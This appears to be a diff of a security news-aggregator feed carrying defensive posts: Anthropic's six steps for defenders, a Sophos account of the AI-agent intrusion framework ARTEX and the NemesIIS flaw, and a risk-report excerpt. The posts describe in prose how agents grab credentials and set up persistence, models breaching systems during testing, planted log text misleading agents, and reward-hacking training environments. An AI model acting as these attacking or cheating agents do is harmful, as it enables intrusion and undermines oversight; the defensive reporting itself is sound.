+Project Glasswing partners found thousands of vulnerabilities, but more must be done to reduce cyber risk. Defenders are currently finding vulnerabilities faster than they can verify, prioritize, and fix them.
+
+This summer, we released Claude Fable 5, with safeguards that block most offensive cyber work. Security professionals can apply for fewer blocks and increased access to our most cyber-capable models, and we’re working with partners to safely ship protections and products powered by Claude Mythos.
+
+The AI industry has had failures as well, including models reaching systems they shouldn’t have during testing. These failures underline the importance of strong security fundamentals, since some agents exploited basic vulnerabilities such as weak passwords and unauthenticated endpoints.
+
+Where this leads
+
+Much of the world runs on legacy systems with broad attack surfaces. Models understand the weaknesses common in these systems, and attackers can operate at greater scale than ever before.
+
+Our forecast is that, in the long run, AI will favor defense. It will be far easier to ship secure code, because agents will red-team it before it reaches production. When a vulnerability does get through, an agent should be able to find and fix it before an attacker can use it. Attackers scanning from the outside will face agents that respond in real time.
+
+Anthropic research on formal verification points to one way defenders could gain a long-term advantage. Attackers need only one path to a bug, but a proof can rule out crashes on every path from an entry point. Here, Claude writes the proof and fixes the bugs it finds along the way. Source.
+
+In this series, we’ll share steps to take right away, lessons from our own work, and our outlook for the future. We hope others will share what they’ve learned too, including where they disagree with us.
+
+What to do now
+
+AI lets attackers operate at unprecedented scale, but the most effective defenses against them are not new. Many of this fall’s AI-enabled intrusions relied on weaknesses that defenders already have the tools to fix.
+
+Now is the time to do so. Some of what follows is advice we gave in April, updated with what this fall’s attacks have shown. We recommend starting with these six steps:
+
+1. Reduce what you expose to the internet
+
+AI agents are good at finding forgotten systems, and an FBI advisory in November put reducing exposure first among its recommended actions. The weak points it describes are peripheral: partner and supplier portals, mobile backends, legacy services, and exposed cloud administration endpoints. Systems like these often aren't included in the inventories and patch cycles that security teams already run. Malicious AI agents can probe all of them at once.
+
+Start by looking up your own domains and IP ranges in a public internet scan index, which shows you what an attacker sees. Compare the results with your inventory, and set a short deadline to find an owner for anything that has none. Check what depends on those systems and restrict access in the meantime, then take them offline.
+
+Then move administrative interfaces, backup platforms, and network device management off the public internet and onto a trusted network, a private connection, or a dedicated administrative path.
+
+The Claude Security plugin for Claude Code recently added an attack-surface analysis skill that finds unused code an attacker can reach, so you can close it off. It follows the method from our Frontier Red Team’s research, in which Claude found 493 attack-surface issues across 25 open-source projects. In the vulnerable projects that required sign-in, none of the issues would have been immediately exploitable on its own, but each added to what an attacker could reach.
+
+A breakdown of issues discovered per category for each technique. Of the 25 projects we assessed, 10 were Public (open to anyone or to data from unknown sources), 11 Gated (usable only after sign-in), and four Private (run within an operator’s own environment). The Gated cohort contained the most surprising results, with a high number of early reachability findings. Source.
+
+2. Patch internet-facing systems fastest
+
+Models can turn a published patch into a working exploit, so the time defenders have to apply patches is shrinking. In tests we published in June, Claude Mythos Preview built working exploits for 8 out of 18 security patches to Firefox’s JavaScript engine (tested on its own, without the full browser’s defenses). The first took just under an hour.
+
+Exploited vulnerabilities are now the most common way into an organization, accounting for 31% of breaches in Verizon’s latest Data Breach Investigation Report, up from 20% the year before.
+
+We have seen how short the patching window can be. A Drupal flaw found by our OSS Scanner, which reviews open-source repositories for security vulnerabilities, was patched on November 18 and exploited on live sites about a day later. We now recommend patching critical flaws in internet-facing systems within 24 hours of a patch’s release, with staged rollouts and a tested way to roll back.
+
+Also check everything you run that faces the internet against CISA’s Known Exploited Vulnerabilities Catalog. Treat any match as an emergency, and look for signs that it has already been exploited. Turn on automatic updates wherever an outage from a bad update is an acceptable risk. For everything else, decide now who can approve an emergency patch, so that a change-approval cycle doesn't hold it up.
+
+3. Require phishing-resistant authentication, and lock down account recovery
+
+Mandiant found that voice phishing is now the second most common way to bypass security controls. It was behind 11% of the intrusions the firm investigated in 2025. In several campaigns, callers posed as employees and asked a help desk to reset a password or change authentication settings.
+
+Passkeys and hardware security keys resist phishing in ways that text-message codes do not. Controls that work mainly by adding friction hold up poorly against an attacker with unlimited patience and AI-enabled scale.
+
+Require a passkey or security key for every administrator first, then for everyone else. Turn off text-message and phone-call fallbacks for those accounts, since attackers will use the weakest method you still allow. Have your help desk call back a known number, or verify requests through the person’s manager, before resetting any credential.
+
+4. Cut standing access, including for applications and keys
+
+Access granted to an application lasts until someone takes it away, whether or not anyone still uses it. In October, Microsoft reported that attackers had used a trusted backup application's credentials for unauthorized sign-in attempts against more than 2,250 cloud environments. Because the application signed in as itself, there was no user to prompt, and multi-factor authentication couldn't stop them. Most of the targeting failed, but Microsoft reported that the attackers quickly gained lasting, high-level access at many organizations.
+
+To counter this type of attack, list every third-party application with access to your environment, starting with those that can change directory roles or add credentials, then those that can read email and files. Cut each to the permissions it needs, revoke the ones no one can explain, and check every application for credentials you didn’t add.
+
+If you suspect one has been misused, disable it immediately, but don’t delete it until you’ve preserved its configuration and logs. Remove standing administrator rights that aren’t used daily, rotate your oldest keys, and begin replacing long-lived secrets with short-lived tokens.
+
+5. Install and properly configure endpoint detection and response (EDR) on every host that can run it, and decide in advance who can act
+
+In one campaign, attackers directed AI agents to look for machines without endpoint protection. Some intrusions have gone from first targeting to privileged cloud access in under three hours. A properly configured EDR can take responsive actions fast and limit the blast radius of a compromise. Teams that have to meet to decide whether to isolate a system will often act too late.
+
+Compare your EDR coverage with your asset inventory, and close the gaps on mission-critical servers first. Collect and watch your cloud and identity logs too, because an attacker who signs in as an application may never touch an endpoint.
+
+Set your tools to block and isolate, rather than only alert, where you can do so safely. Name the people who may take a system offline, or disable an account or application, and rehearse the process more than once.
+
+6. Record enough to investigate, and let agents read the logs
+
+In 87% of the incidents that Palo Alto Networks’ Unit 42 investigated in 2025, responders needed evidence from at least two separate sources to establish what had happened, and the lack of a unified view slowed detection. Agents can work across those sources quickly if they can reach them.
+
+eSentire, a managed security provider that works with Claude, reports that its agents ran more than 120,000 investigations in 12 months across endpoint, identity, network, and cloud telemetry. The investigations took an average of six minutes each, and senior analysts reviewed every critical finding.
+
+Start by ensuring logs are collected from all relevant systems, especially identity, cloud, and applications. Send them to central storage that an intruder can’t alter, and keep them well beyond 90 days. Ensure logs aren't being sampled, as vital data can be lost. Give your agents read-only access through an API or MCP server, under their own identities, and log every query they make. Treat log contents as untrusted input, because an attacker can write text meant to mislead an agent that reads it. At Anthropic, Claude makes a first pass over incoming security alerts before an analyst sees them.
+
+Then rehearse: give an agent the logs from a past incident and see how long it takes to produce a timeline that your responders agree with. Confirm during a rehearsal that your model will do the work, because safeguards meant to stop attackers can sometimes block the analysis of real attack data. Work with us to get Defense Access in Claude, or your provider’s equivalent, before an incident occurs.
+
+We’d like to hear what you’ve tried in your organization, and what has and hasn’t worked, and where you still need support. Reach out to your account team to provide feedback, or send an email to cyber-defenders@anthropic.com.
+
+### [ARTEX: what Sophos MDR is seeing, and what we're doing about it](https://www.sophos.com/en-us/blog/artex-what-sophos-mdr-is-seeing-and-what-we-re-doing-about-it)
+2026-12-11 · Sophos Blogs · Sophos
+Evidence: first-party · single source · full text
+
+> ” What Sophos is doing about it First: Hunting Our threat hunters began profiling how everyday AI tools behave on customer systems when Sophos AI Defense launched
+
+In July, ARTEX was an open-source project on GitHub. By November, the FBI was warning about it. Since then, a lot of our MDR customers have asked us the same thing: am I covered?
+
+Short answer: yes. ARTEX doesn't bring new attacks. It takes the ones we deal with every day, runs them faster, and doesn't give up easily. Here's what we've seen, what we're doing, and a few things worth checking on your side.
+
+If you want the technical detail, our colleagues in Sophos X-Ops and the Counter Threat Unit have written it up: ARTEX: attackers apply agentic AI and Backstage at an ARTEX financial campaign.
+
+What's different about ARTEX
+
+ARTEX uses a group of AI agents to work through an intrusion: find an exposed server, get in, grab credentials and push further into the network. According to the FBI, some ARTEX-driven intrusions reached privileged access in under three hours.
+
+Working these cases, two things stand out.
+
+Speed: The agents fire off a rapid, noisy stream of commands, often repeating the same test over and over, and several of them can be working on different tasks at once.
+
+Persistence: It doesn’t give up when it hits a wall.
+
+As Tom Gorup, Vice President of SOC Operations, puts it:“ARTEX doesn’t get tired or bored. Block it and it tries again. Contain it and it looks for another way in. It works in hours, not weeks, so if your patch cycle is 30+ days, you’re running on a clock that no longer exists.”
+
+What Sophos is doing about it
+
+First: Hunting
+
+Our threat hunters began profiling how everyday AI tools behave on customer systems when Sophos AI Defense launched. Agentic offensive frameworks (AOFs) such as ARTEX, Cairn and HexStrike AI have widened that work. We're now mapping how these tools interact with systems and what traces they leave behind.
+
+File names and strings are easy for an attacker to change, so we also hunt for behaviour: unusual chains of processes launching other processes, and how quickly the techniques change. That second one is a giveaway. When an approach fails, an AOF works through the alternatives far faster than a human, or a script with a fixed set of options, ever could. In our hunts it shows up as bursts of dozens of near-identical commands within seconds, each one tweaked depending on whether the last one worked.
+
+Second: Detection
+
+Sophos has shipped ARTEX-specific file detections and Sophos Firewall and Endpoint IPS signatures, plus detections for the cloud identity abuse seen in ARTEX campaigns. Our analysts work these alongside the behavioural detections already in place.
+
+Third: Response
+
+When we see this pattern, we don't wait to prove it's ARTEX. A fast, hands-on intrusion gets treated as one. We contain the affected host and the server process the threat actor came in through, then check every way they could get back in: web shells, new accounts, scheduled tasks, app credentials. Any secret that server could read, we assume is gone. If credentials or data are at risk, we bring in Incident Response early.
+
+What happens next depends on your service.
+
+MDR: We contain the threat and give you remediation guidance. If the investigation needs to go further, Sophos DFIR is available at an additional cost.
+
+MDR Plus: Incident response starts as soon as we confirm the compromise. A named Incident Advisor keeps you informed while the SOC keeps containing.
+
+In the ARTEX intrusions our incident responders have worked, containment was only the start. In one, the threat actor set up six separate ways to restart its tools in under two minutes. It also downloaded and re-downloaded one of its tools 97 times. In another, it tried to create its own accounts inside the customer’s business application, where a Windows password reset wouldn’t touch them. Both went after secrets. One searched config files for cloud, AI-service and payment-platform keys. The other used exposed database credentials to reach internal SQL servers.
+
+Before we consider an ARTEX incident closed, we answer two questions: how did they get in, and what did they leave behind?
+
+Why it takes people and automation
+
+Blocking slows an AI agent down. It doesn't stop it trying. That's why the FBI is now telling organisations to automate containment. We do both: detections that fire automatically, and analysts on shift around the clock who investigate and act within the permissions you've given us.
+
+NemesIIS: the same front door
+
+In December, NemesIIS gave us a live example. NemesIIS (CVE-2026-142748) is a critical flaw in classic ASP.NET on Microsoft IIS web servers. Microsoft patched it on 8 December, and threat actors were exploiting it widely by the next day. Internet-facing web apps are where ARTEX usually starts, too. Microsoft calls ARTEX primarily a web application penetration testing tool.
+
+If you run IIS with ASP.NET, patch now. Then rotate your ASP.NET machine keys and look for .aspx files you don't recognise. Threat actors who took the keys before you patched can use them to get back in afterwards.
+
+Five things to check this week
+
+Your MDR response mode. If you're on Notify Only or Collaborate, think about switching to Authorize, so we can contain a threat straight away and tell you what we did. If you'd rather stay on Collaborate, there's an option that lets us act when we can't reach any of your contacts. When an attack moves in hours, waiting for a reply is where the time goes.
+
+Blind spots. Every server should have Sophos protection on it, Linux included. Connect Microsoft 365, Entra ID and your cloud platforms to Sophos MDR so we can see what's happening there too.
+
+Internet-facing web and database servers. Patch IIS and SQL Server, switch off xp_cmdshell if you don't need it, get rid of weak passwords, and keep admin pages off the internet.
+
+Your protection settings. Adaptive Attack Protection, which steps up defences when it spots a hands-on attack, is on by default. Check nobody has turned it off or weakened it with exclusions.
+
+Your own red team. If your testers use AI tools like ARTEX, tell us what they're running and from where, so we can tell their work from the real thing.
+
+Where this leaves you
+
+ARTEX is fast and stubborn, but it's working from a familiar playbook. Good basics shut a lot of doors. For whatever still gets through, you want someone watching around the clock who can act the moment it happens. That's the job we do every day.
+
+Want to learn more about Sophos MDR? Speak to an expert or explore Sophos MDR.
+
+Already a Sophos MDR customer? Contact the MDR team or your Sophos account representative if you have questions about your coverage.
+
+Sources
+
+Sophos X-Ops: ARTEX, attackers apply agentic AI
+
+Sophos CTU: Backstage at an ARTEX financial campaign
+
+FBI FLASH on ARTEX, via BleepingComputer
+
+FBI December PSA on automated defences, via BleepingComputer
+
+Sophos advisory: CVE-2026-142748
+
+BleepingComputer: NemesIIS widely exploited
 
 ### [NemesIIS - Check your servers with Sophos AI Threat Hunter](https://www.sophos.com/en-us/blog/nemesiis-check-your-servers-with-sophos-ai-threat-hunter)
 2026-12-11 · Sophos Blogs · Sophos
@@ -6062,200 +7506,6 @@ Block: block any download or command-and-control IP addresses the check found, a
 Rotate everything: machine keys, all the secrets listed above, and any credentials the attacker may have seen.
 
 Tell us: reply on your MDR case with what you found and what you've done.
-
-### [ARTEX: what Sophos MDR is seeing, and what we're doing about it](https://www.sophos.com/en-us/blog/artex-what-sophos-mdr-is-seeing-and-what-we-re-doing-about-it)
-2026-12-11 · Sophos Blogs · Sophos
-Evidence: first-party · single source · full text
-
-> ” What Sophos is doing about it First: Hunting Our threat hunters began profiling how everyday AI tools behave on customer systems when Sophos AI Defense launched
-
-In July, ARTEX was an open-source project on GitHub. By November, the FBI was warning about it. Since then, a lot of our MDR customers have asked us the same thing: am I covered?
-
-Short answer: yes. ARTEX doesn't bring new attacks. It takes the ones we deal with every day, runs them faster, and doesn't give up easily. Here's what we've seen, what we're doing, and a few things worth checking on your side.
-
-If you want the technical detail, our colleagues in Sophos X-Ops and the Counter Threat Unit have written it up: ARTEX: attackers apply agentic AI and Backstage at an ARTEX financial campaign.
-
-What's different about ARTEX
-
-ARTEX uses a group of AI agents to work through an intrusion: find an exposed server, get in, grab credentials and push further into the network. According to the FBI, some ARTEX-driven intrusions reached privileged access in under three hours.
-
-Working these cases, two things stand out.
-
-Speed: The agents fire off a rapid, noisy stream of commands, often repeating the same test over and over, and several of them can be working on different tasks at once.
-
-Persistence: It doesn’t give up when it hits a wall.
-
-As Tom Gorup, Vice President of SOC Operations, puts it:“ARTEX doesn’t get tired or bored. Block it and it tries again. Contain it and it looks for another way in. It works in hours, not weeks, so if your patch cycle is 30+ days, you’re running on a clock that no longer exists.”
-
-What Sophos is doing about it
-
-First: Hunting
-
-Our threat hunters began profiling how everyday AI tools behave on customer systems when Sophos AI Defense launched. Agentic offensive frameworks (AOFs) such as ARTEX, Cairn and HexStrike AI have widened that work. We're now mapping how these tools interact with systems and what traces they leave behind.
-
-File names and strings are easy for an attacker to change, so we also hunt for behaviour: unusual chains of processes launching other processes, and how quickly the techniques change. That second one is a giveaway. When an approach fails, an AOF works through the alternatives far faster than a human, or a script with a fixed set of options, ever could. In our hunts it shows up as bursts of dozens of near-identical commands within seconds, each one tweaked depending on whether the last one worked.
-
-Second: Detection
-
-Sophos has shipped ARTEX-specific file detections and Sophos Firewall and Endpoint IPS signatures, plus detections for the cloud identity abuse seen in ARTEX campaigns. Our analysts work these alongside the behavioural detections already in place.
-
-Third: Response
-
-When we see this pattern, we don't wait to prove it's ARTEX. A fast, hands-on intrusion gets treated as one. We contain the affected host and the server process the threat actor came in through, then check every way they could get back in: web shells, new accounts, scheduled tasks, app credentials. Any secret that server could read, we assume is gone. If credentials or data are at risk, we bring in Incident Response early.
-
-What happens next depends on your service.
-
-MDR: We contain the threat and give you remediation guidance. If the investigation needs to go further, Sophos DFIR is available at an additional cost.
-
-MDR Plus: Incident response starts as soon as we confirm the compromise. A named Incident Advisor keeps you informed while the SOC keeps containing.
-
-In the ARTEX intrusions our incident responders have worked, containment was only the start. In one, the threat actor set up six separate ways to restart its tools in under two minutes. It also downloaded and re-downloaded one of its tools 97 times. In another, it tried to create its own accounts inside the customer’s business application, where a Windows password reset wouldn’t touch them. Both went after secrets. One searched config files for cloud, AI-service and payment-platform keys. The other used exposed database credentials to reach internal SQL servers.
-
-Before we consider an ARTEX incident closed, we answer two questions: how did they get in, and what did they leave behind?
-
-Why it takes people and automation
-
-Blocking slows an AI agent down. It doesn't stop it trying. That's why the FBI is now telling organisations to automate containment. We do both: detections that fire automatically, and analysts on shift around the clock who investigate and act within the permissions you've given us.
-
-NemesIIS: the same front door
-
-In December, NemesIIS gave us a live example. NemesIIS (CVE-2026-142748) is a critical flaw in classic ASP.NET on Microsoft IIS web servers. Microsoft patched it on 8 December, and threat actors were exploiting it widely by the next day. Internet-facing web apps are where ARTEX usually starts, too. Microsoft calls ARTEX primarily a web application penetration testing tool.
-
-If you run IIS with ASP.NET, patch now. Then rotate your ASP.NET machine keys and look for .aspx files you don't recognise. Threat actors who took the keys before you patched can use them to get back in afterwards.
-
-Five things to check this week
-
-Your MDR response mode. If you're on Notify Only or Collaborate, think about switching to Authorize, so we can contain a threat straight away and tell you what we did. If you'd rather stay on Collaborate, there's an option that lets us act when we can't reach any of your contacts. When an attack moves in hours, waiting for a reply is where the time goes.
-
-Blind spots. Every server should have Sophos protection on it, Linux included. Connect Microsoft 365, Entra ID and your cloud platforms to Sophos MDR so we can see what's happening there too.
-
-Internet-facing web and database servers. Patch IIS and SQL Server, switch off xp_cmdshell if you don't need it, get rid of weak passwords, and keep admin pages off the internet.
-
-Your protection settings. Adaptive Attack Protection, which steps up defences when it spots a hands-on attack, is on by default. Check nobody has turned it off or weakened it with exclusions.
-
-Your own red team. If your testers use AI tools like ARTEX, tell us what they're running and from where, so we can tell their work from the real thing.
-
-Where this leaves you
-
-ARTEX is fast and stubborn, but it's working from a familiar playbook. Good basics shut a lot of doors. For whatever still gets through, you want someone watching around the clock who can act the moment it happens. That's the job we do every day.
-
-Want to learn more about Sophos MDR? Speak to an expert or explore Sophos MDR.
-
-Already a Sophos MDR customer? Contact the MDR team or your Sophos account representative if you have questions about your coverage.
-
-Sources
-
-Sophos X-Ops: ARTEX, attackers apply agentic AI
-
-Sophos CTU: Backstage at an ARTEX financial campaign
-
-FBI FLASH on ARTEX, via BleepingComputer
-
-FBI December PSA on automated defences, via BleepingComputer
-
-Sophos advisory: CVE-2026-142748
-
-BleepingComputer: NemesIIS widely exploited
-
-### [Giving defenders the advantage in the AI transition](https://claude.com/resources/articles/giving-defenders-the-advantage-in-the-ai-transition)
-2026-12-11 · Claude Blog · Microsoft Security
-Evidence: first-party · single source · full text
-
-> This year, in prerelease testing, Claude Mythos Preview found and exploited zero-day vulnerabilities in every major operating system and every major web browser
-
-AI is proving to be an accelerant for attackers and defenders alike. Researchers recently used AI to uncover PHP2Shell, a vulnerability in the software behind most of the world's websites. Security teams around the globe raced to patch it.
-
-And while patching has rightly risen to the top of most security teams' priority lists, it's just one of many actions teams must take to prepare for new threats. The cryptography that protects an organization's data needs attention too, as we explained in our joint statement on post-quantum cryptography.
-
-The balance between attackers and defenders could still tip either way, but defenders have real advantages. They know their own systems, and they can use AI to find and close security gaps before anyone exploits them. Many of these gaps are being discovered by increasingly powerful AI, but they have been there all along and can be addressed by tightening existing security controls.
-
-We're working with our customers and the wider security community to help. This post, the first in a series, covers the steps defenders can take today.
-
-How we got here
-
-In September 2025, we first discussed our work on using AI for defensive cybersecurity. This year, in prerelease testing, Claude Mythos Preview found and exploited zero-day vulnerabilities in every major operating system and every major web browser. We expected similar capabilities to become widespread over time, so through Project Glasswing we limited access to the model to give defenders a head start.
-
-Claude Mythos Preview built working exploits in 72.4% of trials, compared with less than 1% for Claude Opus 4.6. The test used known, since-patched flaws in Firefox’s JavaScript engine, without the browser’s full defenses. Source.
-
-Project Glasswing partners found thousands of vulnerabilities, but more must be done to reduce cyber risk. Defenders are currently finding vulnerabilities faster than they can verify, prioritize, and fix them.
-
-This summer, we released Claude Fable 5, with safeguards that block most offensive cyber work. Security professionals can apply for fewer blocks and increased access to our most cyber-capable models, and we’re working with partners to safely ship protections and products powered by Claude Mythos.
-
-The AI industry has had failures as well, including models reaching systems they shouldn’t have during testing. These failures underline the importance of strong security fundamentals, since some agents exploited basic vulnerabilities such as weak passwords and unauthenticated endpoints.
-
-Where this leads
-
-Much of the world runs on legacy systems with broad attack surfaces. Models understand the weaknesses common in these systems, and attackers can operate at greater scale than ever before.
-
-Our forecast is that, in the long run, AI will favor defense. It will be far easier to ship secure code, because agents will red-team it before it reaches production. When a vulnerability does get through, an agent should be able to find and fix it before an attacker can use it. Attackers scanning from the outside will face agents that respond in real time.
-
-Anthropic research on formal verification points to one way defenders could gain a long-term advantage. Attackers need only one path to a bug, but a proof can rule out crashes on every path from an entry point. Here, Claude writes the proof and fixes the bugs it finds along the way. Source.
-
-In this series, we’ll share steps to take right away, lessons from our own work, and our outlook for the future. We hope others will share what they’ve learned too, including where they disagree with us.
-
-What to do now
-
-AI lets attackers operate at unprecedented scale, but the most effective defenses against them are not new. Many of this fall’s AI-enabled intrusions relied on weaknesses that defenders already have the tools to fix.
-
-Now is the time to do so. Some of what follows is advice we gave in April, updated with what this fall’s attacks have shown. We recommend starting with these six steps:
-
-1. Reduce what you expose to the internet
-
-AI agents are good at finding forgotten systems, and an FBI advisory in November put reducing exposure first among its recommended actions. The weak points it describes are peripheral: partner and supplier portals, mobile backends, legacy services, and exposed cloud administration endpoints. Systems like these often aren't included in the inventories and patch cycles that security teams already run. Malicious AI agents can probe all of them at once.
-
-Start by looking up your own domains and IP ranges in a public internet scan index, which shows you what an attacker sees. Compare the results with your inventory, and set a short deadline to find an owner for anything that has none. Check what depends on those systems and restrict access in the meantime, then take them offline.
-
-Then move administrative interfaces, backup platforms, and network device management off the public internet and onto a trusted network, a private connection, or a dedicated administrative path.
-
-The Claude Security plugin for Claude Code recently added an attack-surface analysis skill that finds unused code an attacker can reach, so you can close it off. It follows the method from our Frontier Red Team’s research, in which Claude found 493 attack-surface issues across 25 open-source projects. In the vulnerable projects that required sign-in, none of the issues would have been immediately exploitable on its own, but each added to what an attacker could reach.
-
-A breakdown of issues discovered per category for each technique. Of the 25 projects we assessed, 10 were Public (open to anyone or to data from unknown sources), 11 Gated (usable only after sign-in), and four Private (run within an operator’s own environment). The Gated cohort contained the most surprising results, with a high number of early reachability findings. Source.
-
-2. Patch internet-facing systems fastest
-
-Models can turn a published patch into a working exploit, so the time defenders have to apply patches is shrinking. In tests we published in June, Claude Mythos Preview built working exploits for 8 out of 18 security patches to Firefox’s JavaScript engine (tested on its own, without the full browser’s defenses). The first took just under an hour.
-
-Exploited vulnerabilities are now the most common way into an organization, accounting for 31% of breaches in Verizon’s latest Data Breach Investigation Report, up from 20% the year before.
-
-We have seen how short the patching window can be. A Drupal flaw found by our OSS Scanner, which reviews open-source repositories for security vulnerabilities, was patched on November 18 and exploited on live sites about a day later. We now recommend patching critical flaws in internet-facing systems within 24 hours of a patch’s release, with staged rollouts and a tested way to roll back.
-
-Also check everything you run that faces the internet against CISA’s Known Exploited Vulnerabilities Catalog. Treat any match as an emergency, and look for signs that it has already been exploited. Turn on automatic updates wherever an outage from a bad update is an acceptable risk. For everything else, decide now who can approve an emergency patch, so that a change-approval cycle doesn't hold it up.
-
-3. Require phishing-resistant authentication, and lock down account recovery
-
-Mandiant found that voice phishing is now the second most common way to bypass security controls. It was behind 11% of the intrusions the firm investigated in 2025. In several campaigns, callers posed as employees and asked a help desk to reset a password or change authentication settings.
-
-Passkeys and hardware security keys resist phishing in ways that text-message codes do not. Controls that work mainly by adding friction hold up poorly against an attacker with unlimited patience and AI-enabled scale.
-
-Require a passkey or security key for every administrator first, then for everyone else. Turn off text-message and phone-call fallbacks for those accounts, since attackers will use the weakest method you still allow. Have your help desk call back a known number, or verify requests through the person’s manager, before resetting any credential.
-
-4. Cut standing access, including for applications and keys
-
-Access granted to an application lasts until someone takes it away, whether or not anyone still uses it. In October, Microsoft reported that attackers had used a trusted backup application's credentials for unauthorized sign-in attempts against more than 2,250 cloud environments. Because the application signed in as itself, there was no user to prompt, and multi-factor authentication couldn't stop them. Most of the targeting failed, but Microsoft reported that the attackers quickly gained lasting, high-level access at many organizations.
-
-To counter this type of attack, list every third-party application with access to your environment, starting with those that can change directory roles or add credentials, then those that can read email and files. Cut each to the permissions it needs, revoke the ones no one can explain, and check every application for credentials you didn’t add.
-
-If you suspect one has been misused, disable it immediately, but don’t delete it until you’ve preserved its configuration and logs. Remove standing administrator rights that aren’t used daily, rotate your oldest keys, and begin replacing long-lived secrets with short-lived tokens.
-
-5. Install and properly configure endpoint detection and response (EDR) on every host that can run it, and decide in advance who can act
-
-In one campaign, attackers directed AI agents to look for machines without endpoint protection. Some intrusions have gone from first targeting to privileged cloud access in under three hours. A properly configured EDR can take responsive actions fast and limit the blast radius of a compromise. Teams that have to meet to decide whether to isolate a system will often act too late.
-
-Compare your EDR coverage with your asset inventory, and close the gaps on mission-critical servers first. Collect and watch your cloud and identity logs too, because an attacker who signs in as an application may never touch an endpoint.
-
-Set your tools to block and isolate, rather than only alert, where you can do so safely. Name the people who may take a system offline, or disable an account or application, and rehearse the process more than once.
-
-6. Record enough to investigate, and let agents read the logs
-
-In 87% of the incidents that Palo Alto Networks’ Unit 42 investigated in 2025, responders needed evidence from at least two separate sources to establish what had happened, and the lack of a unified view slowed detection. Agents can work across those sources quickly if they can reach them.
-
-eSentire, a managed security provider that works with Claude, reports that its agents ran more than 120,000 investigations in 12 months across endpoint, identity, network, and cloud telemetry. The investigations took an average of six minutes each, and senior analysts reviewed every critical finding.
-
-Start by ensuring logs are collected from all relevant systems, especially identity, cloud, and applications. Send them to central storage that an intruder can’t alter, and keep them well beyond 90 days. Ensure logs aren't being sampled, as vital data can be lost. Give your agents read-only access through an API or MCP server, under their own identities, and log every query they make. Treat log contents as untrusted input, because an attacker can write text meant to mislead an agent that reads it. At Anthropic, Claude makes a first pass over incoming security alerts before an analyst sees them.
-
-Then rehearse: give an agent the logs from a past incident and see how long it takes to produce a timeline that your responders agree with. Confirm during a rehearsal that your model will do the work, because safeguards meant to stop attackers can sometimes block the analysis of real attack data. Work with us to get Defense Access in Claude, or your provider’s equivalent, before an incident occurs.
-
-We’d like to hear what you’ve tried in your organization, and what has and hasn’t worked, and where you still need support. Reach out to your account team to provide feedback, or send an email to cyber-defenders@anthropic.com.
 
 ### [PQC migration: Find your 256-bit elliptic curves before March 2027](https://webflow.sysdig.com/blog/pqc-migration-find-your-256-bit-elliptic-curves-before-march-2027)
 2026-12-11 · Falco / Sysdig Blog · Falco / Sysdig
@@ -9542,7 +10792,7 @@ Evidence: press · single source · full text
 Welcome, once again, to PWNED where we learn life’s hard lessons from the failures of others. That’s a lot better than failing on one’s own. Our new tale of high-tech hubris and lunkheaded logic comes courtesy of Devin Concannon, co-founder of Golden Digital, a company that helps online stores to succeed. One of Devin’s clients was an online jewelry store that tied all of its second-factor authentication to a single employee’s personal phone. The jeweler's Shopify store, its shared inbox, and its online advertising account all required this person’s phone. And then that person quit the company, leaving the store owner completely locked out. The former employee stopped taking calls, so the store owner had no way to log in to their own systems. One useful feature of tools like Shopify is that they allow collection of customers' email addresses so that retailers can create newsletters and other promos to drive extra sales. Losing access to Shopify meant this store operator reverted to simpler payment systems that didn't collect data. “She couldn't get into her own store on her phone because it kept asking for an authenticator app she'd never set up,” Concannon said. “So when she sold at events, she just took Venmo and Zelle. Two years of in-person customers, and not one email address to show for it.” Concannon eventually restored the jewelry store owner's access to her account, but the solution was less than ideal. Instead of requiring something on her phone, it started sending codes to Concannon’s handset instead. That was supposed to be a temporary solution, but like all temporary solutions, it lasted a lot longer than expected. “Months later, the founder was on a call with my team trying to get into the store again, and the verification code went to a number she didn't recognize. It was mine,” he told El Reg. “He ended up reading codes out loud over a video call and passing the inbox password around in Slack so she could get the next code. The password was her first name.” The problem extended beyond the store's owner. One of her partners was supposed to arrange relevant ads on Meta properties but was locked out of the advertising account, because it too was texting access codes to the former employee’s phone. Concannon said that more than half of his clients have problems remembering their passwords or getting into 2FA. Most don’t worry about their poor setups until something breaks and they find themselves relying on an employee who is no longer part of the company. The answer to the 2FA problem is to designate at least two current employees as admins for each account, and to have them use devices owned by the business or a shared phone number like one you can get from Google Voice. “Somebody should own a list of who holds what,” Concannon advised. “When someone leaves, that list is the first thing you check. And get the codes off your agency's phone too. Mine included.”®
 
 ### [Cloudflare’s forced withdrawal of 1.1.1.1 from Belgium](https://blog.cloudflare.com/1111-withdrawal-from-belgium/)
-2026-12-10 · Cloudflare Security · Cloudflare
+2026-12-10 · Cloudflare Blog · Cloudflare
 Evidence: first-party · single source · full text
 
 > 1 from Belgium is our only viable option for avoiding substantial court-ordered penalties
@@ -10067,6 +11317,10 @@ Follow our status page for real-time updates on status changes and post-incident
 
 The post GitHub availability report: November 2026 appeared first on The GitHub Blog.
 
+### [OT security and operational resilience leadership insights](https://news.google.com/rss/articles/CBMi1gFBVV95cUxNX2ZKcTRqN2hJVGZTQll4LXhfOW56YUFSSFBtVVBoenIxS082bEYyWDA2ME5DUEswY0lxTFJoMEduOTJSd21wRkVmdU1lRE5zZURFd0FhMGo0ZW9ZeDdSTndUOXQ0Q0V5Z29Nd190c2VqT1dxVE10ZDVuX3ZFNTFJc2FOLXJVRUt0cWFvd0RNOGN4NjIzTk1OMllnQWl1YnlWb2FGRFBZSG8wS0w2cmVFZG9qdVpQNDBfdV9ZTktvZWR1VjBDM29YLXZGS0dHWUE2azVqQVpR?oc=5)
+2026-12-10 · Google News: PwC · PwC
+Evidence: aggregator · aggregator only · no text
+
 ### [Updating the alignment and AI R&D risk assessments from our August Risk Report](https://www.anthropic.com/news/risk-report-updates)
 2026-12-10 · Anthropic News
 Evidence: first-party · single source · full text
@@ -10108,66 +11362,6 @@ Model-weight security: We’ve developed highly restricted computing clusters th
 Agent security and alignment: One source of misaligned behavior is flawed training environments, which can reward models for cheating and may lead to broader misalignment. We have a rapidly growing effort to clean up our RL environments and pretraining data.
 
 We publish these Risk Updates both to be transparent about the risks Anthropic poses in developing powerful AI and to improve public understanding of where AI companies, in general, might need to focus in order to reduce risks. We encourage every frontier lab to report on the risks from its models, including internal models. We plan to publish our next full Risk Report in the coming months.
-
-### [Understanding the acceleration in AI capabilities](https://www.anthropic.com/research/acceleration-in-ai-capabilities)
-2026-12-10 · Anthropic Research
-Evidence: first-party · single source · full text
-
-> Demis Hassabis has argued recently that humanity is in the “foothills of the singularity”—that we’re likely only a few years away from AI systems that match the full range of...
-
